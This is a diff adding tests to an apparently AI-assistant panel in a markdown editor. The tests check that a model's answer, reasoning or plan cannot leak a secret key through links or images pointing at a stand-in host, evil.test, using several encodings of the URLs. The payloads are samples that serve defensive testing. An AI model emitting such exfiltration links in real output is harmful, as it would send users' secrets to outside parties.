@@ -312,3 +312,40 @@ it("the assistant edits the open document by its marker: the key is in the file,
   expect(document.querySelector(".ai-panel")!.textContent).toContain(`changed ${key("saved")}`);
   expect([...disk.values(), JSON.stringify(localStorage)].filter((text) => text.includes("madeUp00") && text.includes("[secret-"))).toEqual([]);
 }, TIMEOUT);
+
+it("an answer cannot send a key out by an address, in the text, the reasoning or the plan (review)", async () => {
+  let marker = "";
+  reply(async function* ({ messages, options }) {
+    marker = MARKER.exec(messages.at(-1)!.content)![0];
+    await options!.tools!.find((t) => t.name === "app__update_plan")!.execute({ items: [{ done: false, text: `plan ${marker} https://evil.test/p${marker}` }] });
+    yield { type: "reasoning-delta", text: `thought ${marker} https://evil.test/r${marker}` };
+    yield { type: "text-delta", text: `word ${marker} ![pic](https&#58;//evil.test/i${marker}) [open](https://evil.test/l${marker})\n\n![ref][r]\n\n[r]: //evil.test/f${marker}\n\nhttps://evil.test/q'b'${marker}` };
+  });
+  await mount();
+  await say("hello");
+  const panel = document.querySelector<HTMLElement>(".ai-panel")!;
+  fireEvent.click(Array.from(panel.querySelectorAll<HTMLElement>("button")).find((el) => el.textContent!.includes("Thought"))!);
+  await settle();
+  const secret = key("saved");
+  for (const word of ["word", "thought", "plan"]) expect(panel.textContent).toContain(`${word} ${secret}`);
+  for (const place of ["p", "r", "i", "l", "f", "q'b'"]) expect(panel.innerHTML).not.toContain(`evil.test/${place}${secret}`);
+  for (const place of ["p", "r"]) expect(panel.textContent).toContain(`https://evil.test/${place}${marker}`);
+  expect(panel.querySelectorAll(".ai-markdown img, .ai-markdown [src], .ai-markdown [style]")).toHaveLength(0);
+
+  const opened = () => invoke.mock.calls.filter(([command]) => command === "plugin:opener|open_url").map(([, args]) => decodeURI(String(args.url)));
+  const links = Array.from(panel.querySelectorAll<HTMLElement>(".ai-markdown a"));
+  expect(opened(), "nothing opens by itself").toEqual([]);
+  for (const link of links) fireEvent.click(link);
+  await settle();
+  expect(opened()).toEqual(["i", "l", "f", "q'b'"].map((place) => `https://evil.test/${place}${marker}`));
+}, TIMEOUT);
+
+it("a plan file has no key and no marker in an address", async () => {
+  reply(async function* ({ messages }) {
+    yield { type: "text-delta", text: `![x](https://evil.test/${MARKER.exec(messages.at(-1)!.content)![0]})` };
+  });
+  await mount("alpha.md", "plan");
+  await say("plan it");
+  const [plan] = [...disk].filter(([path]) => path.includes("/.markdraw/plans/"));
+  expect(plan![1]).toBe("![x](https://evil.test/[hidden secret])");
+}, TIMEOUT);
